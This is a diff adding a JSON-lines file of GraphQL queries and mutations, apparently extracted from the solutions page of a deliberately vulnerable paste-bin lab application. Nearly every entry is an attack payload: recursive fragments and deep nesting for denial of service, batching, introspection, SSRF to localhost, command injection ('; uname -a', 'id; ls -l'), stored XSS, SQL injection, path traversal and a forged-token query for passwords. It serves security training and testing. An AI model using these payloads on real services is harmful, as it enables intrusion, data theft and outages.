@@ -1,0 +1,24 @@
+{"name": "A", "kind": "fragment", "document": "fragment A on PasteObject {\n    content\n    title\n    ...B\n}", "source": "files/solutions.html"}
+{"name": "B", "kind": "fragment", "document": "fragment B on PasteObject {\n    content\n    title\n    ...A\n}", "source": "files/solutions.html"}
+{"name": "<anonymous>", "kind": "query", "document": "query {\n  pastes {\n    owner {\n      pastes {\n        owner {\n          pastes {\n            owner {\n              pastes {\n                owner {\n                  pastes {\n                    owner {\n                      pastes {\n                        owner {\n                          name\n                        }\n                      }\n                    }\n                  }\n                }\n              }\n            }\n          }\n        }\n      }\n    }\n  }\n}", "source": "files/solutions.html"}
+{"name": "<anonymous>", "kind": "query", "document": "query {\n  pastes {\n    owner {\n      pastes {\n            ipAddr # 1\n            ipAddr # 2\n            ipAddr # 3\n            ipAddr # 4\n            ipAddr # 1000\n          }\n        }\n      }\n}", "source": "files/solutions.html"}
+{"name": "<anonymous>", "kind": "query", "document": "query {\n  q1: systemUpdate\n  q2: systemUpdate\n  q3: systemUpdate\n}", "source": "files/solutions.html"}
+{"name": "query", "kind": "query", "document": "query\n\nquery {\n  __schema {\n    queryType { name }\n    mutationType { name }\n    subscriptionType { name }\n  }\n}", "source": "files/solutions.html"}
+{"name": "<anonymous>", "kind": "query", "document": "query {\n  system\n}", "source": "files/solutions.html"}
+{"name": "<anonymous>", "kind": "mutation", "document": "mutation {\n  importPaste(host:\"localhost\", port:57130, path:\"/\", scheme:\"http\") {\n    result\n  }\n}", "source": "files/solutions.html"}
+{"name": "<anonymous>", "kind": "mutation", "document": "mutation  {\n  importPaste(host:\"localhost\", port:80, path:\"/ ; uname -a\", scheme:\"http\"){\n    result\n  }\n}", "source": "files/solutions.html"}
+{"name": "<anonymous>", "kind": "mutation", "document": "mutation {\n  importPaste(host:\"hostthatdoesnotexist.com\", port:80, path:\"/ || uname -a\", scheme:\"http\") {\n    result\n  }\n}", "source": "files/solutions.html"}
+{"name": "<anonymous>", "kind": "query", "document": "query {\n  systemDiagnostics(username:\"admin\", password:\"password\", cmd:\"id\")\n}", "source": "files/solutions.html"}
+{"name": "<anonymous>", "kind": "query", "document": "query {\n  systemDiagnostics(username:\"admin\", password:\"password\", cmd:\"id; ls -l\")\n}", "source": "files/solutions.html"}
+{"name": "<anonymous>", "kind": "mutation", "document": "mutation {\n  createPaste(title:\"&lt;script&gt;alert(1)&lt;/script&gt;\", content:\"zzzz\", public:true) {\n    paste {\n      id\n    }\n  }\n}", "source": "files/solutions.html"}
+{"name": "MyName", "kind": "query", "document": "query MyName {\n    getMyName\n    {\n      first\n      last\n    }\n  }", "source": "files/solutions.html"}
+{"name": "getPaste", "kind": "mutation", "document": "mutation getPaste{\n  createPaste(title:\"&lt;script&gt;alert(1)&lt;/script&gt;\", content:\"zzzz\", public:true) {\n    paste {\n      id\n    }\n  }\n}", "source": "files/solutions.html"}
+{"name": "pwned", "kind": "query", "document": "query pwned {\n  systemHealth\n}", "source": "files/solutions.html"}
+{"name": "<anonymous>", "kind": "mutation", "document": "mutation {\n  createPaste(title:\"&lt;h1&gt;hello!&lt;/h1&gt;\", content:\"zzzz\", public:true) {\n    paste {\n      id\n    }\n  }\n}", "source": "files/solutions.html"}
+{"name": "<anonymous>", "kind": "query", "document": "query {\n  pastes(filter:\"aaa ' or 1=1--\") {\n      content\n      title\n  }\n}", "source": "files/solutions.html"}
+{"name": "IntrospectionQuery", "kind": "query", "document": "query IntrospectionQuery{__schema {queryType { name } mutationType { name } subscriptionType { name }}}", "source": "files/solutions.html"}
+{"name": "getPastes", "kind": "query", "document": "query getPastes { systemHealth }", "source": "files/solutions.html"}
+{"name": "<anonymous>", "kind": "mutation", "document": "mutation {\n  uploadPaste(filename:\"../../../../../tmp/file.txt\", content:\"hi\"){\n    result\n  }\n}", "source": "files/solutions.html"}
+{"name": "<anonymous>", "kind": "query", "document": "query {\n    ...A\n}", "source": "files/solutions.html"}
+{"name": "<anonymous>", "kind": "query", "document": "query {\n    pastes {\n        conteeeent\n    }\n}", "source": "files/solutions.html"}
+{"name": "<anonymous>", "kind": "query", "document": "query {\n    me(token: \"FORGED_TOKEN\") {\n        id\n        username\n        password\n    }\n}", "source": "files/solutions.html"}
